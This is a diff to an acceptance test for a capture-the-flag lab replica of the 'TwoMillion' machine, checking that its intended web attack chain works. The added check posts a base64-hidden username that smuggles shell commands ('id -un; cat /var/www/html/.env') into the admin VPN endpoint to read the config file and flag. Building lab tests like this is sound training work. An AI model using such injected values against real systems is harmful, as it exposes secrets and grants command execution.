@@ -3,7 +3,9 @@ from __future__ import annotations
 
 import base64
 import codecs
+import json
 import os
+from pathlib import Path
 import secrets
 
 import requests
@@ -11,6 +13,8 @@ import urllib3
 
 urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
 
+ROOT = Path(__file__).resolve().parents[3]
+FLAGS = json.loads((ROOT / "labs/twomillion/flags/releases/1.0.0.json").read_text(encoding="utf-8"))["flags"]
 BASE = os.environ.get("TWOMILLION_TARGET", "http://twomillion-target").rstrip("/")
 session = requests.Session()
 session.headers.update({"Host": "2million.trytopwn.test"})
@@ -33,6 +37,10 @@ def main() -> None:
     landing = call("GET", "/")
     check(landing.status_code == 200 and "Hack The Box" in landing.text,
           "Captured public landing page is served")
+
+    env_http = call("GET", "/.env")
+    check(env_http.status_code == 404 and FLAGS["web"] not in env_http.text,
+          "Application configuration is not directly downloadable over HTTP")
 
     invite_page = call("GET", "/invite")
     check(invite_page.status_code == 200 and "inviteapi.min.js" in invite_page.text,
@@ -134,7 +142,20 @@ def main() -> None:
         "Admin VPN route returns the generated profile for a named account",
     )
 
-    print("TwoMillion application acceptance: PASS", flush=True)
+    injected_username = base64.b64decode("Y2k7IGlkIC11bjsgY2F0IC92YXIvd3d3L2h0bWwvLmVudiAj").decode("ascii")
+    injected = call(
+        "POST",
+        "/api/v1/admin/vpn/generate",
+        json={"username": injected_username},
+    )
+    check(
+        injected.status_code == 200
+        and "www-data" in injected.text
+        and FLAGS["web"] in injected.text,
+        "Admin VPN command injection executes as www-data and returns the exact Web Flag",
+    )
+
+    print("TwoMillion full Web attack-chain acceptance: PASS", flush=True)
 
 
 if __name__ == "__main__":
